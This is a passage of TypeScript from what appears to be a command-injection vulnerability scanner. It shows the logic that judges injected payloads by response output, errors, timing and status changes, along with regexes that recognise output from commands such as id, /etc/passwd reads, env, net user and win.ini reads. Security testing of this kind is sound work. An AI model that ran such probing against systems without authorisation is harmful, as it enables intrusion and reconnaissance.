+  1801→  ): Partial<CMDTestResult> {
+  1802→
+  1803→    const body = result.bodySnippet;
+  1804→
+  1805→    // ========================================================================
+  1806→    // 1. OUTPUT PATTERN MATCHING (Highest Confidence)
+  1807→    // ========================================================================
+  1808→    if (!payload.blind && payload.outputPatterns && payload.outputPatterns.length > 0) {
+  1809→      for (const pattern of payload.outputPatterns) {
+  1810→        if (pattern.test(body)) {
+  1811→          const match = body.match(pattern)?.[0]?.substring(0, 100) || '';
+  1812→          
+  1813→          // Detect platform from successful match
+  1814→          const detectedPlatform = this.detectPlatformFromOutput(body, payload.platform);
+  1815→          
+  1816→          return {
+  1817→            isVulnerable: true,
+  1818→            confidence: 0.95,
+  1819→            evidence: `Command output detected: ${match}`,
+  1820→            detectionMethod: 'output',
+  1821→            detectedPlatform
+  1822→          };
+  1823→        }
+  1824→      }
+  1825→    }
+  1826→
+  1827→    // ========================================================================
+  1828→    // 2. GENERIC OUTPUT PATTERNS (Even without specific patterns)
+  1829→    // ========================================================================
+  1830→    if (!payload.blind) {
+  1831→      const genericDetection = this.detectGenericCommandOutput(body, payload.command);
+  1832→      if (genericDetection.detected) {
+  1833→        return {
+  1834→          isVulnerable: true,
+  1835→          confidence: genericDetection.confidence,
+  1836→          evidence: genericDetection.evidence,
+  1837→          detectionMethod: 'output',
+  1838→          detectedPlatform: genericDetection.platform
+  1839→        };
+  1840→      }
+  1841→    }
+  1842→
+  1843→    // ========================================================================
+  1844→    // 3. ERROR MESSAGE ANALYSIS (Command Execution Errors)
+  1845→    // ========================================================================
+  1846→    const errorDetection = this.detectExecutionErrors(body, payload);
+  1847→    if (errorDetection.detected) {
+  1848→      return {
+  1849→        isVulnerable: true,
+  1850→        confidence: errorDetection.confidence,
+  1851→        evidence: errorDetection.evidence,
+  1852→        detectionMethod: 'error-message',
+  1853→        detectedPlatform: errorDetection.platform
+  1854→      };
+  1855→    }
+  1856→
+  1857→    // ========================================================================
+  1858→    // 4. TIMING-BASED BLIND DETECTION (Real Analysis)
+  1859→    // ========================================================================
+  1860→    if (payload.blind && baseline) {
+  1861→      const timingAnalysis = this.analyzeTiming(result.responseTimeMs, baseline.responseTimeMs, payload);
+  1862→      if (timingAnalysis.isVulnerable) {
+  1863→        return {
+  1864→          isVulnerable: true,
+  1865→          confidence: timingAnalysis.confidence,
+  1866→          evidence: timingAnalysis.evidence,
+  1867→          detectionMethod: 'timing',
+  1868→          timeDifferenceMs: timingAnalysis.timeDiff
+  1869→        };
+  1870→      }
+  1871→    }
+  1872→
+  1873→    // Also check timing without baseline for obvious delays
+  1874→    if (payload.blind && !baseline) {
+  1875→      const expectedDelay = payload.expectedDelayMs || 5000;
+  1876→      if (result.responseTimeMs > expectedDelay * 0.65) {
+  1877→        return {
+  1878→          isVulnerable: true,
+  1879→          confidence: 0.70,
+  1880→          evidence: `Significant delay (${result.responseTimeMs}ms vs normal <2000ms) indicates possible command execution`,
+  1881→          detectionMethod: 'timing',
+  1882→          timeDifferenceMs: result.responseTimeMs - 1000 // Assume ~1s normal
+  1883→        };
+  1884→      }
+  1885→    }
+  1886→
+  1887→    // ========================================================================
+  1888→    // 5. BEHAVIORAL ANALYSIS (Response Changes)
+  1889→    // ========================================================================
+  1890→    if (baseline && !payload.blind) {
+  1891→      // Significant body length change could indicate command output appended
+  1892→      const lengthDiff = result.bodyLength - baseline.bodyLength;
+  1893→      if (Math.abs(lengthDiff) > 50 && result.statusCode === baseline.statusCode) {
+  1894→        // Body changed significantly but status stayed same
+  1895→        const hasNewContent = this.hasNewContent(result.bodySnippet, baseline.bodyHash);
+  1896→        if (hasNewContent) {
+  1897→          return {
+  1898→            isVulnerable: true,
+  1899→            confidence: 0.58,
+  1900→            evidence: `Response body changed by ${lengthDiff} bytes compared to baseline`,
+  1901→            detectionMethod: 'behavioral'
+  1902→          };
+  1903→        }
+  1904→      }
+  1905→    }
+  1906→
+  1907→    // ========================================================================
+  1908→    // 6. STATUS CODE CHANGES
+  1909→    // ========================================================================
+  1910→    if (baseline && result.statusCode !== baseline.statusCode) {
+  1911→      // Some commands cause different status codes when they execute
+  1912→      if ([200, 201, 202].includes(result.statusCode) && ![200, 201, 202].includes(baseline.statusCode)) {
+  1913→        return {
+  1914→          isVulnerable: true,
+  1915→          confidence: 0.52,
+  1916→          evidence: `Status code changed from ${baseline.statusCode} to ${result.statusCode} after injection`,
+  1917→          detectionMethod: 'status-code'
+  1918→        };
+  1919→      }
+  1920→    }
+  1921→
+  1922→    return { isVulnerable: false, confidence: 0, evidence: '', detectionMethod: 'output' };
+  1923→  }
+  1924→
+  1925→  /**
+  1926→   * Detect generic command output patterns
+  1927→   */
+  1928→  private detectGenericCommandOutput(
+  1929→    body: string,
+  1930→    command: string
+  1931→  ): { detected: boolean; confidence: number; evidence: string; platform?: string } {
+  1932→    
+  1933→    // Unix/Linux command outputs
+  1934→    const unixOutputs: Array<{ patterns: RegExp[]; cmd: string; desc: string }> = [
+  1935→      { patterns: [/uid=\d+\([\w-]+\)\s+gid=\d+/], cmd: 'id', desc: 'id command output format' },
+  1936→      { patterns: [/(root|daemon|bin|sys|games|man|mail|news|uucp|proxy|www-data|backup|list|irc|gnats|nobody)/], cmd: 'whoami', desc: 'Unix username in output' },
+  1937→      { patterns: [/^[\w-]+:x:\d+:\d+:[\w]*:[\w/]*:\/[\w]*:[\w/]*$/m], cmd: 'passwd', desc: '/etc/passwd line format' },
+  1938→      { patterns: [/Linux\s+\d+\.\d+\.\d+[\w.-]*\s+\#\d+-\w+/], cmd: 'uname', desc: 'uname -a output format' },
+  1939→      { patterns: [/total\s+\d+\s*-/m], cmd: 'ls', desc: 'ls -la output format' },
+  1940→      { patterns: [/drwx[rwx-]+\s+\d+\s+\w+\s+\w+\s+\d+\s+\w+\s+\d+\s*:?/], cmd: 'ls-long', desc: 'long ls output' },
+  1941→      { patterns: [/Active Internet Connections/m], cmd: 'netstat', desc: 'netstat output' },
+  1942→      { patterns: [/PID\s+TTY\s+TIME\s+CMD/m], cmd: 'ps', desc: 'ps output header' },
+  1943→      { patterns: [/^[A-Z_]+=[\/\w.:.-]+$/m], cmd: 'env', desc: 'Environment variable format' },
+  1944→      { patterns: [/root@[\w.-]+/], cmd: 'prompt', desc: 'Root prompt style' },
+  1945→      { patterns: [/VULNERABLE/i], cmd: 'echo', desc: 'Verification string found' },
+  1946→    ];
+  1947→
+  1948→    for (const uo of unixOutputs) {
+  1949→      if (uo.patterns.some(p => p.test(body))) {
+  1950→        // Make sure it's relevant to the tested command
+  1951→        if (command.includes(uo.cmd) || uo.cmd === 'prompt' || uo.cmd === 'echo') {
+  1952→          return {
+  1953→            detected: true,
+  1954→            confidence: 0.88,
+  1955→            evidence: `${uo.desc}: ${body.match(uo.patterns.find(p => p.test(body)))?.[0]?.substring(0, 80)}`,
+  1956→            platform: 'linux'
+  1957→          };
+  1958→        }
+  1959→      }
+  1960→    }
+  1961→
+  1962→    // Windows command outputs
+  1963→    const windowsOutputs: Array<{ patterns: RegExp[]; cmd: string; desc: string }> = [
+  1964→      { patterns: [/Windows IP Configuration/i], cmd: 'ipconfig', desc: 'ipconfig header' },
+  1965→      { patterns: [/OS Name:\s*Windows/i], cmd: 'systeminfo', desc: 'systeminfo OS field' },
+  1966→      { patterns: [/User accounts for\\s*\\\w+/i], cmd: 'net user', desc: 'net user output' },
+  1967→      { patterns: [/\[fonts\]/im], cmd: 'win.ini', desc: 'win.ini section header' },
+  1968→      { patterns: [/for 16-bit app support/im], cmd: 'system.ini', desc: 'system.ini legacy text' },
+  1969→      { patterns: [/Host Name:\s*\S+/im], cmd: 'hostname', desc: 'hostname output' },
+  1970→      { patterns: [/Image Name\s+PID\s+Session Name/m], cmd: 'tasklist', desc: 'tasklist header' },
+  1971→      { patterns: [/Volume Serial Number is\s*[A-F0-9-]+/im], cmd: 'dir', desc: 'dir volume info' },
+  1972→      { patterns: [/\\[a-z-]+\\/i], cmd: 'whoami-win', desc: 'Windows domain\\user format' },
+  1973→      { patterns: [/Microsoft Windows \[/i], cmd: 'ver', desc: 'ver command output' },
+  1974→    ];
+  1975→
+  1976→    for (const wo of windowsOutputs) {
+  1977→      if (wo.patterns.some(p => p.test(body))) {
+  1978→        if (command.includes(wo.cmd) || wo.cmd === 'whoami-win') {
+  1979→          return {
+  1980→            detected: true,
+  1981→            confidence: 0.88,
+  1982→            evidence: `${wo.desc}: ${body.match(wo.patterns.find(p => p.test(body)))?.[0]?.substring(0, 80)}`,
+  1983→            platform: 'windows'
+  1984→          };
+  1985→        }
+  1986→      }
+  1987→    }
+  1988→
+  1989→    return { detected: false, confidence: 0, evidence: '' };
+  1990→  }
+  1991→
+  1992→  /**
+  1993→   * Detect platform from output content
+  1994→   */
+  1995→  private detectPlatformFromOutput(body: string, payloadPlatforms: string[]): string | undefined {
+  1996→    // Strong Windows indicators
+  1997→    if (/\\[a-z-]+\\/i.test(body) || /Windows IP Configuration/i.test(body) ||
+  1998→        /\[fonts\]/i.test(body) || /Volume Serial Number/i.test(body) ||
+  1999→        /Microsoft Windows/i.test(body) || /User accounts for/i.test(body)) {
+  2000→      return 'windows';
+
+[showing lines 1-2000 of 2621; use offset=2001 with limit to continue reading]
